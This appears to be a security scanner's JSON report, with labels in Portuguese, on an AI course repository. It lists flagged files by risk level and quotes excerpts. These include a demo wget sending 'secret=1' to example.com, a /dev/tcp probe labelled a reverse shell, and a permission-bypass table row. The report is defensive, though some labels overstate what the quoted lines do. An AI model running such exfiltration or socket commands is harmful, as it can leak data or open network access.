@@ -1,0 +1,232 @@
+[
+ {
+  "commit": "354f8e746e7b220ee93696c3739e50f1f9cadced",
+  "data": "2026-12-23",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 3,
+  "trechos": [
+   [
+    "Permissão ampla ou proteção desligada",
+    "interviews/questions/agents/pick-the-permission-mode.md",
+    36,
+    "| <U+0060>bypassPermissions<U+0060> | Approves everything | Only a container you are willing to throw away |"
+   ],
+   [
+    "Envio de dado para fora",
+    "manuals/agent-substrate-101/capture/demos/tool-sandbox/run.sh",
+    67,
+    "task \"send data out by name\" \"nslookup example.com 2>&1 | tail -2; wget -T 5 -q -O- 'http://example.com/?secret=1'; echo wget_exit=\\$?\""
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "manuals/agent-substrate-101/capture/lab/X-remote-store-pg/_scripts/x0b-wait.sh",
+    21,
+    "echo \"tcp to 10.0.2.2:19000 from guest: $(timeout 5 bash -c '</dev/tcp/10.0.2.2/19000' 2>&1 && echo open || echo closed-or-refused)\" | tee -a 01-health-after-wa"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "phases/00-setup-and-tooling/07-docker-for-ai/code/Dockerfile",
+    32,
+    "--index-url https://download.pytorch.org/whl/cu124"
+   ],
+   [
+    "Monta e prepara código recebido para executar",
+    "phases/19-capstone-projects/72-code-exec-metric/code/main.py",
+    97,
+    "compiled = compile(CODE, \"<candidate>\", \"exec\")"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "manuals/agent-substrate-101/capture/lab/X-remote-store-pg/_scripts/x0b-wait.sh"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "manuals/agent-substrate-101/capture/demos/tool-sandbox/run.sh"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "phases/15-autonomous-systems/10-claude-code-permission-modes/code/main.py"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "certifications/claude/lessons/30-developer-application-capstone/code/main.py"
+   ],
+   [
+    "alto",
+    "Monta e prepara código recebido para executar",
+    "phases/19-capstone-projects/72-code-exec-metric/code/main.py"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "manuals/agent-substrate-101/figures/src/fig-6-5.js"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "interviews/questions/agents/pick-the-permission-mode.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "phases/00-setup-and-tooling/07-docker-for-ai/code/Dockerfile"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "manuals/agent-substrate-101/capture/lab/S-ax-model/_scripts/s12-kagent-analyze.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "certifications/claude/lessons/13-application-security-and-secrets/code/main.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "manuals/agent-substrate-101/capture/lab/V-validation/_scripts/v4-items-5-12.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "certifications/mcpa/lessons/22-trust-boundaries/code/main.py"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "phases/15-autonomous-systems/18-llama-guard/code/main.ts"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem) (poder sensível)",
+    "phases/19-capstone-projects/15-constitutional-safety-harness/code/main.ts"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "phases/14-agent-engineering/37-runtime-feedback-loops/code/main.py"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "certifications/mcpa/lessons/12-the-resources-primitive/code/main.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "manuals/agent-substrate-101/capture/demos/stateful-agent/run.sh"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "manuals/sglang-101/capture/run.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "certifications/aws/lessons/121-mcp-service-capstone/code/service.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    ".claude/skills/lesson-screen/templates/helper.js"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "manuals/_shared/marks.js"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "manuals/agent-substrate-101/capture/demos/idle-suspender/suspender.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "certifications/aws/lessons/28-prompt-injection-and-output-validation/code/main.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "manuals/agent-substrate-101/capture/lab/_scripts/a1-provision.sh"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "manuals/langchain-101/capture/lab/T22-sec-fs-permissions-mac/code/adv5.py"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "certifications/mcpa/lessons/09-reading-server-manifests/code/main.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "certifications/claude/lessons/13-application-security-and-secrets/code/main.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: padrão de busca)",
+    "phases/13-tools-and-protocols/15-mcp-security-tool-poisoning/code/main.py"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "site/agent-skills/ai-engineering-from-scratch/SKILL.md"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "manuals/langchain-101/capture/lab/T03-checkpoint-cost-x86/t03_ckpt.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
+    "certifications/aws/lessons/141-securing-ai-service-integrations/code/main.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: padrão de busca)",
+    "phases/11-llm-engineering/12-guardrails/code/guardrails.py"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "manuals/agent-substrate-101/capture/lab/K-kagent/scripts/k01-provision.sh"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "certifications/claude/lessons/19-claude-code-memory-rules-skills-and-ci/outputs/migration-review-skill/SKILL.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "manuals/langchain-101/capture/demos/failure-drill/drill.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "phases/15-autonomous-systems/10-claude-code-permission-modes/code/main.py"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "manuals/langchain-101/capture/lab/T18-evaluate-leak-x86/._t18_summarize.py"
+   ]
+  ],
+  "cobertura": [
+   4981,
+   20844
+  ]
+ }
+]
